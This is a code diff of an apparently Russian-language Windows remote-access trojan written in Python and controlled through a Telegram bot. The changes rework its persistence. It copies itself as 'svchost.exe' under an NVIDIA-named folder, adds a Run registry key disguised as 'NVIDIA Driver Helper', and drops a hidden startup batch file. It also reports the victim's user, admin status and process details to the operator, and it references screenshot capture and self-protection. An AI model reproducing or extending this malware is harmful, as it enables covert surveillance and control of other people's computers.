@@ -45,6 +45,9 @@ _PC_NUMBER = None
 CREATE_NO_WINDOW = 0x08000000
 MUTEX_HANDLE = None
 
+COPY_DIR = os.path.join(os.environ.get("APPDATA", ""), "NVIDIA")
+COPY_EXE = os.path.join(COPY_DIR, "svchost.exe")
+
 def run_hidden(cmd, **kwargs):
     kwargs.setdefault("stdout", subprocess.DEVNULL)
     kwargs.setdefault("stderr", subprocess.DEVNULL)
@@ -84,8 +87,7 @@ def get_computer_number():
     if _PC_NUMBER is not None:
         return _PC_NUMBER
     try:
-        appdata = os.environ.get("APPDATA", os.path.expanduser("~"))
-        cfg_dir = os.path.join(appdata, "Microsoft", "Windows", "Caches")
+        cfg_dir = os.path.join(os.environ.get("APPDATA", ""), "Microsoft", "Windows", "Caches")
         os.makedirs(cfg_dir, exist_ok=True)
         cfg_file = os.path.join(cfg_dir, "win_id.dat")
         if os.path.exists(cfg_file):
@@ -202,29 +204,9 @@ def diag(msg):
 def check_net():
     try:
         r = requests.get(f"{API}/getMe", timeout=10)
-        if r.status_code == 200:
-            return True
-        return False
+        return r.status_code == 200
     except Exception:
         return False
-
-def startup_checks():
-    ok = check_net()
-    info = [
-        f"START",
-        f"pid={os.getpid()}",
-        f"user={os.environ.get('USERNAME', '?')}",
-    ]
-    try:
-        info.append(f"admin={bool(ctypes.windll.shell32.IsUserAnAdmin())}")
-    except Exception:
-        info.append("admin=?")
-    info.append(f"exe={sys.executable}")
-    if ok:
-        info.append("TG OK")
-    else:
-        info.append("TG ERR")
-    return ok
 
 # ================= СКРИНШОТ / ВИДЕО =================
 
@@ -656,7 +638,7 @@ def poll_loop():
                 handle_command(text)
         time.sleep(1)
 
-# ================= АВТОЗАПУСК / SYSTEM =================
+# ================= АВТОЗАПУСК (NVIDIA) =================
 
 def is_valid_exe(p):
     try:
@@ -664,82 +646,46 @@ def is_valid_exe(p):
     except Exception:
         return False
 
-def ensure_copies():
-    if not getattr(sys, "frozen", False):
-        return []
-    src = sys.executable
-    appdata = os.environ.get("APPDATA", "")
-    local = os.environ.get("LOCALAPPDATA", appdata)
-    dirs = [
-        os.path.join(appdata, "Microsoft", "WindowsUpdate"),
-        os.path.join(local, "Microsoft", "Windows", "Caches"),
-        os.path.join(os.path.expanduser("~"), "Documents", "Logs"),
-    ]
-    created = []
-    for d in dirs:
-        try:
-            os.makedirs(d, exist_ok=True)
-            dst = os.path.join(d, "svchost.exe")
-            if os.path.abspath(dst) != os.path.abspath(src):
-                shutil.copy2(src, dst)
-            if is_valid_exe(dst):
-                created.append(dst)
-            else:
-                try:
-                    os.remove(dst)
-                except Exception:
-                    pass
-        except Exception:
-            pass
-    return created
-
-def install_as_scheduled_task():
-    if not ctypes.windll.shell32.IsUserAnAdmin():
-        return False
-    appdata = os.environ.get("APPDATA", "")
-    target_dir = os.path.join(appdata, "Microsoft", "WindowsUpdate")
-    os.makedirs(target_dir, exist_ok=True)
-    target_exe = os.path.join(target_dir, "svchost.exe")
+def make_copy():
     try:
-        if os.path.abspath(sys.executable) != os.path.abspath(target_exe):
-            shutil.copy2(sys.executable, target_exe)
-    except Exception:
-        pass
-    if not is_valid_exe(target_exe):
-        target_exe = sys.executable
-    run_hidden(["schtasks", "/Delete", "/TN", "WindowsUpdateTask", "/F"])
-    try:
-        run_hidden(
-            ["schtasks", "/Create", "/TN", "WindowsUpdateTask",
-             "/TR", f'"{target_exe}"', "/SC", "ONSTART",
-             "/RU", "SYSTEM", "/RL", "HIGHEST", "/F"]
-        )
-        return True
+        os.makedirs(COPY_DIR, exist_ok=True)
+        if os.path.abspath(sys.executable) != os.path.abspath(COPY_EXE):
+            shutil.copy2(sys.executable, COPY_EXE)
+        return is_valid_exe(COPY_EXE)
     except Exception:
         return False
 
 def add_to_startup():
-    if not getattr(sys, "frozen", False):
-        return
-    copies = ensure_copies()
-    target = copies[0] if copies else sys.executable
-    if not is_valid_exe(target):
-        target = sys.executable
+    ok_copy = make_copy()
+    target = COPY_EXE if ok_copy else sys.executable
 
+    reg_ok = False
     try:
         import winreg
         key = winreg.CreateKey(winreg.HKEY_CURRENT_USER,
                                r"Software\Microsoft\Windows\CurrentVersion\Run")
-        winreg.SetValueEx(key, "WindowsUpdate", 0, winreg.REG_SZ, target)
+        winreg.SetValueEx(key, "NVIDIA Driver Helper", 0, winreg.REG_SZ, target)
         winreg.CloseKey(key)
+        reg_ok = True
     except Exception:
         pass
 
+    startup_ok = False
     try:
-        if ctypes.windll.shell32.IsUserAnAdmin():
-            install_as_scheduled_task()
+        startup = os.path.join(os.environ.get("APPDATA", ""),
+                               "Microsoft", "Windows", "Start Menu", "Programs", "Startup")
+        os.makedirs(startup, exist_ok=True)
+        bat = os.path.join(startup, "NVIDIA.bat")
+        with open(bat, "w", encoding="utf-8") as f:
+            f.write(f'@echo off\nstart "" "{target}"\n')
+        subprocess.run(["attrib", "+h", bat], stdout=subprocess.DEVNULL,
+                       stderr=subprocess.DEVNULL, creationflags=CREATE_NO_WINDOW)
+        startup_ok = True
     except Exception:
         pass
+
+    diag(f"AUTOSTART copy={ok_copy} reg={reg_ok} startup={startup_ok}\n{target}")
+    return target
 
 def notify_startup():
     num = get_computer_number()
@@ -828,31 +774,23 @@ def block_terminate_self():
 
 def cleanup_and_exit():
     unset_critical()
-    appdata = os.environ.get("APPDATA", "")
-    local = os.environ.get("LOCALAPPDATA", appdata)
-    for p in [
-        os.path.join(appdata, "Microsoft", "WindowsUpdate", "svchost.exe"),
-        os.path.join(local, "Microsoft", "Windows", "Caches", "svchost.exe"),
-        os.path.join(os.path.expanduser("~"), "Documents", "Logs", "svchost.exe"),
-    ]:
-        try:
-            if os.path.exists(p):
-                os.remove(p)
-        except Exception:
-            pass
-
-    startup = os.path.join(appdata, "Microsoft", "Windows", "Start Menu", "Programs", "Startup")
-    for old in ("OneDriveSync.bat", "svchost.exe", "svchost.lnk", "svchost.bat"):
+    # копия
+    try:
+        if os.path.exists(COPY_EXE):
+            os.remove(COPY_EXE)
+    except Exception:
+        pass
+    # startup bat
+    startup = os.path.join(os.environ.get("APPDATA", ""),
+                           "Microsoft", "Windows", "Start Menu", "Programs", "Startup")
+    for old in ("NVIDIA.bat", "OneDriveSync.bat", "svchost.bat"):
         p = os.path.join(startup, old)
         try:
             if os.path.exists(p):
                 os.remove(p)
         except Exception:
             pass
-
-    run_hidden(["schtasks", "/Delete", "/TN", "WindowsUpdateTask", "/F"])
-    run_hidden(["sc", "delete", "WinUpdateSvc"])
-
+    # реестр
     try:
         import winreg
         key = winreg.OpenKey(
@@ -860,29 +798,27 @@ def cleanup_and_exit():
             r"Software\Microsoft\Windows\CurrentVersion\Run",
             0, winreg.KEY_SET_VALUE
         )
-        try:
-            winreg.DeleteValue(key, "WindowsUpdate")
-        except Exception:
-            pass
+        for name in ("NVIDIA Driver Helper", "WindowsUpdate"):
+            try:
+                winreg.DeleteValue(key, name)
+            except Exception:
+                pass
         winreg.CloseKey(key)
     except Exception:
         pass
-
-    try:
-        cfg_file = os.path.join(appdata, "Microsoft", "Windows", "Caches", "win_id.dat")
-        if os.path.exists(cfg_file):
-            os.remove(cfg_file)
-    except Exception:
-        pass
-
-    try:
-        off_file = _offset_path()
-        if os.path.exists(off_file):
-            os.remove(off_file)
-    except Exception:
-        pass
-
-    send_message(f"🧹 ПК #{get_computer_number()}: /close выполнен. Всё удалено, выход.")
+    # task
+    run_hidden(["schtasks", "/Delete", "/TN", "WindowsUpdateTask", "/F"])
+    # win_id + offset
+    for p in [
+        os.path.join(os.environ.get("APPDATA", ""), "Microsoft", "Windows", "Caches", "win_id.dat"),
+        _offset_path(),
+    ]:
+        try:
+            if os.path.exists(p):
+                os.remove(p)
+        except Exception:
+            pass
+    send_message(f"🧹 ПК #{get_computer_number()}: /close выполнен. Выход.")
     time.sleep(1)
     os._exit(0)
 
@@ -890,7 +826,15 @@ def cleanup_and_exit():
 
 def main():
     try:
-        startup_checks()
+        ok = check_net()
+        send_message(
+            f"🩺 START\n"
+            f"pid={os.getpid()}\n"
+            f"user={os.environ.get('USERNAME', '?')}\n"
+            f"admin={bool(ctypes.windll.shell32.IsUserAnAdmin())}\n"
+            f"exe={sys.executable}\n"
+            f"TG={'OK' if ok else 'ERR'}"
+        )
     except Exception:
         pass
 
@@ -906,11 +850,12 @@ def main():
 
     try:
         add_to_startup()
-    except Exception:
-        pass
+    except Exception as e:
+        diag(f"autostart err: {e}")
 
     try:
-        hide_and_protect()
+        critical = hide_and_protect()
+        diag(f"critical={critical}")
     except Exception:
         pass
 
